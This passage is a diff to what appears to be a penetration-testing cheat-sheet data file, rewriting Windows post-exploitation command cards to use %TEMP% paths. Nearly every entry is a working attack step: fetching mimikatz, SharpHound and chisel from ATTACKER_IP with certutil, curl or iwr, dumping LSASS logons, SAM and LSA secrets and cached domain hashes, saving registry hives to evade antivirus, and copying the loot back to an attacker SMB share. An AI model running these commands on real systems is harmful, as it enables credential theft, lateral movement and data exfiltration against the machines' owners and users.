+    "cmd": "cmd /c \"echo %TEMP%\"",
+    "explanation": "Your real Temp path - the evil-winrm upload / download below needs it with forward slashes"
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/mk.txt",
+    "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
-    "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "cmd": "download C:/Windows/Temp/mk.txt",
-    "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps"
-   },
-   {
-    "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\mk.txt \\\\ATTACKER_IP\\s\\ ",
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\mk.txt \\\\ATTACKER_IP\\s\\mk.txt\"",
     "explanation": "No evil-winrm? Start impacket-smbserver s . -smb2support -username k -password k on Kali first, then copy mk.txt back over it",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -18777,20 +18752,10 @@
     "route": "A shell on the box"
    },
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
     "explanation": "Save the three hives - nothing for AV to catch",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV or will not run"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "explanation": "Save the three hives - nothing for AV to catch",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps",
     "fallback": true,
     "useWhen": "mimikatz is deleted by AV or will not run"
    },
@@ -18804,7 +18769,7 @@
     "env": "kali"
    },
    {
-    "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\sam \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sys \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sec \\\\ATTACKER_IP\\s\\ ",
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam & copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys & copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
     "explanation": "On the box: copy the hives to that share",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -18812,8 +18777,8 @@
     "fallback": true
    },
    {
-    "cmd": "download C:/Windows/Temp/sam",
-    "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for C:\\Windows\\Temp\\sys and C:\\Windows\\Temp\\sec",
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
+    "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for %TEMP%\\sys and %TEMP%\\sec. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps",
@@ -18828,13 +18793,13 @@
     "env": "kali"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\mimikatz.exe %TEMP%\\mk.exe\"",
     "explanation": "On the box: mimikatz from the shared drive",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "DUMP",
     "route": "RDP session on the box",
@@ -18842,33 +18807,33 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/mimikatz.exe -o %TEMP%\\mk.exe\"",
     "explanation": "curl.exe from cmd - -o, not -OutFile",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
     "explanation": "The PowerShell form",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
+    "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets exit > %TEMP%\\mk.txt\"",
+    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
    {
-    "cmd": "copy C:\\Windows\\Temp\\mk.txt \\\\tsclient\\evil\\ ",
+    "cmd": "cmd /c \"copy %TEMP%\\mk.txt \\\\tsclient\\evil\\mk.txt\"",
     "explanation": "RDP: mk.txt lands in ~/evil on Kali through the shared drive",
     "section": "DUMP",
     "route": "RDP session on the box"
@@ -18881,7 +18846,7 @@
     "route": "RDP session on the box"
    },
    {
-    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec\"",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
     "explanation": "Save the three hives - nothing for AV to catch. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "section": "DUMP",
     "route": "RDP session on the box",
@@ -18889,7 +18854,7 @@
     "useWhen": "mimikatz is deleted by AV or will not run"
    },
    {
-    "cmd": "robocopy C:\\Windows\\Temp \\\\tsclient\\evil sam sys sec",
+    "cmd": "cmd /c \"robocopy %TEMP% \\\\tsclient\\evil sam sys sec\"",
     "explanation": "Copy the hives back to ~/evil over the same shared drive",
     "section": "DUMP",
     "route": "RDP session on the box",
@@ -19023,7 +18988,7 @@
   "description": "Multiple ways to get local account hashes. Always try reg save first (simplest). Volume Shadow Copy if reg save fails. These hashes enable pass-the-hash to other machines.",
   "commands": [
    {
-    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak\"",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam.bak && reg save HKLM\\SYSTEM %TEMP%\\sys.bak\"",
     "explanation": "Simplest method: save the SAM and SYSTEM hives with reg save (needs admin). Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    },
    {
@@ -19098,7 +19063,7 @@
     "explanation": "Create a Volume Shadow Copy when the live hive is locked / reg save is blocked"
    },
    {
-    "cmd": "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM C:\\Windows\\Temp\\sam.bak",
+    "cmd": "cmd /c \"copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM %TEMP%\\sam.bak\"",
     "explanation": "Copy SAM out of the shadow copy"
    },
    {
@@ -20466,57 +20431,54 @@
     "env": "kali"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
     "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd"
+    "route": "A shell on the box"
    },
    {
-    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/mimikatz.exe -o %TEMP%\\mk.exe\"",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl and -OutFile is read as a user name (it prompts for a password)",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
     "explanation": "iwr from cmd needs powershell -c in front - plain iwr / wget are 'not recognized' in cmd",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
     "fallback": true
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
+    "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
+    "section": "DUMP",
+    "route": "A shell on the box"
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets lsadump::cache exit > %TEMP%\\mk.txt\"",
+    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
+    "section": "DUMP",
+    "route": "A shell on the box"
+   },
+   {
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "ps",
+    "cmd": "cmd /c \"echo %TEMP%\"",
+    "explanation": "Your real Temp path - the evil-winrm upload / download below needs it with forward slashes"
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/mk.txt",
+    "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"lsadump::cache\" \"exit\"",
-    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds",
-    "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "cmd": "download C:/Windows/Temp/mk.txt",
-    "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps"
-   },
-   {
-    "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\mk.txt \\\\ATTACKER_IP\\s\\ ",
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\mk.txt \\\\ATTACKER_IP\\s\\mk.txt\"",
     "explanation": "No evil-winrm? Start impacket-smbserver s . -smb2support -username k -password k on Kali first, then copy mk.txt back over it",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -20530,20 +20492,10 @@
     "route": "A shell on the box"
    },
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
     "explanation": "Save the three hives - nothing for AV to catch",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV or will not run"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "explanation": "Save the three hives - nothing for AV to catch",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps",
     "fallback": true,
     "useWhen": "mimikatz is deleted by AV or will not run"
    },
@@ -20557,7 +20509,7 @@
     "env": "kali"
    },
    {
-    "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\sam \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sys \\\\ATTACKER_IP\\s\\ & copy C:\\Windows\\Temp\\sec \\\\ATTACKER_IP\\s\\ ",
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam & copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys & copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
     "explanation": "On the box: copy the hives to that share",
     "section": "DUMP",
     "route": "A shell on the box",
@@ -20565,8 +20517,8 @@
     "fallback": true
    },
    {
-    "cmd": "download C:/Windows/Temp/sam",
-    "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for C:\\Windows\\Temp\\sys and C:\\Windows\\Temp\\sec",
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
+    "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for %TEMP%\\sys and %TEMP%\\sec. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps",
@@ -20581,13 +20533,13 @@
     "env": "kali"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\mimikatz.exe %TEMP%\\mk.exe\"",
     "explanation": "On the box: mimikatz from the shared drive",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "DUMP",
     "route": "RDP session on the box",
@@ -20595,33 +20547,33 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/mimikatz.exe -o %TEMP%\\mk.exe\"",
     "explanation": "curl.exe from cmd - -o, not -OutFile",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
     "explanation": "The PowerShell form",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"lsadump::cache\" \"exit\"",
-    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds",
+    "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets lsadump::cache exit > %TEMP%\\mk.txt\"",
+    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
    {
-    "cmd": "copy C:\\Windows\\Temp\\mk.txt \\\\tsclient\\evil\\ ",
+    "cmd": "cmd /c \"copy %TEMP%\\mk.txt \\\\tsclient\\evil\\mk.txt\"",
     "explanation": "RDP: mk.txt lands in ~/evil on Kali through the shared drive",
     "section": "DUMP",
     "route": "RDP session on the box"
@@ -20634,7 +20586,7 @@
     "route": "RDP session on the box"
    },
    {
-    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec\"",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
     "explanation": "Save the three hives - nothing for AV to catch. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "section": "DUMP",
     "route": "RDP session on the box",
@@ -20642,7 +20594,7 @@
     "useWhen": "mimikatz is deleted by AV or will not run"
    },
    {
-    "cmd": "robocopy C:\\Windows\\Temp \\\\tsclient\\evil sam sys sec",
+    "cmd": "cmd /c \"robocopy %TEMP% \\\\tsclient\\evil sam sys sec\"",
     "explanation": "Copy the hives back to ~/evil over the same shared drive",
     "section": "DUMP",
     "route": "RDP session on the box",
@@ -20876,11 +20828,11 @@
   ],
   "alternatives": [
    {
-    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
-    "explanation": "[WIN] Chisel client on a Windows target: pull chisel.exe from ~/evil (cd ~/evil && python3 -m http.server 8081). evil-winrm: upload chisel.exe C:/Windows/Temp/chisel.exe · RDP: copy \\\\tsclient\\evil\\chisel.exe C:\\Windows\\Temp\\"
+    "cmd": "cmd /c \"certutil -urlcache -split -f http://ATTACKER_IP:8081/chisel.exe %TEMP%\\chisel.exe\"",
+    "explanation": "[WIN] Chisel client on a Windows target: pull chisel.exe from ~/evil (cd ~/evil && python3 -m http.server 8081). evil-winrm: upload chisel.exe %TEMP%/chisel.exe · RDP: copy \\\\tsclient\\evil\\chisel.exe %TEMP%\\"
    },
    {
-    "cmd": "start /b C:\\Windows\\Temp\\chisel.exe client ATTACKER_IP:8000 R:socks",
+    "cmd": "cmd /c \"start /b %TEMP%\\chisel.exe client ATTACKER_IP:8000 R:socks\"",
     "explanation": "[WIN] Same reverse SOCKS from Windows. start /b on a cmd rev shell so the client does not take your prompt; from PowerShell use Start-Process -WindowStyle Hidden"
    },
    {
@@ -21074,7 +21026,7 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\SharpHound.exe %TEMP%\\sh.exe\"",
     "explanation": "On the box: SharpHound from the shared drive",
     "section": "ON THE BOX",
     "route": "RDP",
@@ -21082,7 +21034,7 @@
     "env": "windows"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe %TEMP%\\sh.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "ON THE BOX",
     "route": "RDP",
@@ -21091,7 +21043,7 @@
     "env": "windows"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile %TEMP%\\sh.exe\"",
     "explanation": "The PowerShell form",
     "section": "ON THE BOX",
     "route": "RDP",
@@ -21099,7 +21051,7 @@
     "env": "windows"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe %TEMP%\\sh.exe\"",
     "explanation": "SharpHound from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "ON THE BOX",
     "route": [
@@ -21112,42 +21064,33 @@
    {
     "section": "ON THE BOX",
     "fallback": true,
-    "cmd": "curl http://ATTACKER_IP:8081/SharpHound.exe -o C:\\Windows\\Temp\\sh.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/SharpHound.exe -o %TEMP%\\sh.exe\"",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ]
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile %TEMP%\\sh.exe\"",
     "explanation": "The PowerShell form",
     "section": "ON THE BOX",
     "route": [
-     "cmd (rev shell)"
-    ],
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "env": "windows"
-   },
-   {
-    "section": "ON THE BOX",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "cmd": "iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
-    "route": [
+     "cmd (rev shell)",
      "PowerShell (evil-winrm)"
     ],
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
     "env": "windows"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sh.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\sh.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "ON THE BOX",
     "fallback": true
    },
    {
-    "cmd": "C:\\Windows\\Temp\\sh.exe -c All",
+    "cmd": "cmd /c \"%TEMP%\\sh.exe -c All\"",
     "explanation": "Run it - the zip lands in the current directory",
     "section": "ON THE BOX",
     "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds.",
@@ -21859,22 +21802,6 @@
     "explanation": "Load PowerView into the evil-winrm session once, straight from Kali, then run the bare cmdlets below. Defender / AMSI may block it: the error names AMSI or 'malicious content' - then SharpHound from the BloodHound card is the fallback",
     "section": "LOAD",
     "route": "PowerShell (evil-winrm)"
-   },
-   {
-    "cmd": "upload PowerView.ps1 C:/Windows/Temp/PowerView.ps1",
-    "explanation": "evil-winrm's own upload (run from ~/evil), when the download is blocked",
-    "section": "LOAD",
-    "route": "PowerShell (evil-winrm)",
-    "fallback": true,
-    "useWhen": "the IEX download is blocked"
-   },
-   {
-    "cmd": ". C:\\Windows\\Temp\\PowerView.ps1",
-    "explanation": "Dot-source the uploaded copy into the session",
-    "section": "LOAD",
-    "route": "PowerShell (evil-winrm)",
-    "fallback": true,
-    "useWhen": "you uploaded it instead"
    }
   ],
   "expected": "PowerView loads with no output, then each cmdlet returns objects. An error about execution policy means the -ep bypass was dropped.",
@@ -21900,6 +21827,30 @@
   ],
   "install": "PowerView ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 but must be transferred to the target. SharpView is a separate compiled .NET port and is not in Kali — download a release build yourself.",
   "alternatives": [
+   {
+    "section": "LOAD",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "the IEX download is blocked",
+    "cmd": "cmd /c \"echo %TEMP%\"",
+    "explanation": "Your real Temp path - the evil-winrm upload / download below needs it with forward slashes"
+   },
+   {
+    "cmd": "upload PowerView.ps1 C:/Users/<USER>/AppData/Local/Temp/PowerView.ps1",
+    "explanation": "evil-winrm's own upload (run from ~/evil), when the download is blocked. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
+    "section": "LOAD",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "the IEX download is blocked"
+   },
+   {
+    "cmd": ". $env:TEMP\\PowerView.ps1",
+    "explanation": "Dot-source the uploaded copy into the session",
+    "section": "LOAD",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "you uploaded it instead"
+   },
    {
     "cmd": "Get-DomainUser -Properties samaccountname,description | fl",
     "explanation": "User inventory with descriptions - passwords get written in description fields",
@@ -21985,13 +21936,13 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\PowerView.ps1 C:\\Windows\\Temp\\PowerView.ps1",
